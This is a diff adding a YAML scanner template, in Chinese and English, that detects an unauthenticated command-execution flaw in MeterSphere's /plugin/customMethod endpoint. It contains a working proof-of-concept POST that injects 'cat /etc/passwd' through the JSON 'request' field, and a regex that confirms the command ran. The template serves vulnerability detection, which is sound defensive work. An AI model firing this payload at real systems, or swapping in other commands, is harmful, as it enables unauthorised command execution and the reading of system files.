@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-metersphere-custommethod-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /plugin/customMethod
+    Headers: 'Content-Type: application/json'
+    PostData: '{"entry": "Evil", "request": "cat /etc/passwd"}'
+    AdditionalParams: ''
+    Remark: 通过插件自定义方法接口注入执行 cat /etc/passwd
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: regex
+    Content: 'root:[x*]:0:0:'
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: ''
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [java]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: MeterSphere plugin/customMethod 未授权远程命令执行
+    Description: |
+      MeterSphere 开源持续测试平台的 /plugin/customMethod 接口存在脚本注入，
+      攻击者通过 JSON 报文的 request 字段直接注入系统命令执行。
+      判定依据（**强特征回显**）：执行 cat /etc/passwd 后响应体正则命中
+      root:[x*]:0:0:（/etc/passwd 的 root 行专属格式），只有命令真的执行才回显，
+      误报率极低。
+      已知边界：本模板只执行 cat /etc/passwd 无害命令；接口加了鉴权但可达的
+      版本会漏报。
+    Solution: |
+      升级 MeterSphere 到官方修复版本；对 /plugin/ 相关接口做鉴权与输入过滤，
+      禁止将用户输入拼入命令/脚本执行。
+  en:
+    Name: MeterSphere plugin/customMethod Unauthenticated Remote Command Execution
+    Description: |
+      The /plugin/customMethod endpoint of the MeterSphere open-source testing platform
+      is prone to script injection; the request field of the JSON body directly executes
+      system commands.
+      Detection (strong echo): running cat /etc/passwd makes the response match the regex
+      root:[x*]:0:0: — the dedicated root line format of /etc/passwd, only echoed when the
+      command actually runs, so false positives are minimal.
+      Known limits: the template only runs the harmless cat /etc/passwd command;
+      builds with authentication on this route will be missed.
+    Solution: |
+      Upgrade MeterSphere to the official fixed build; enforce auth and input filtering
+      on /plugin/ endpoints and never concatenate user input into command/script
+      execution.
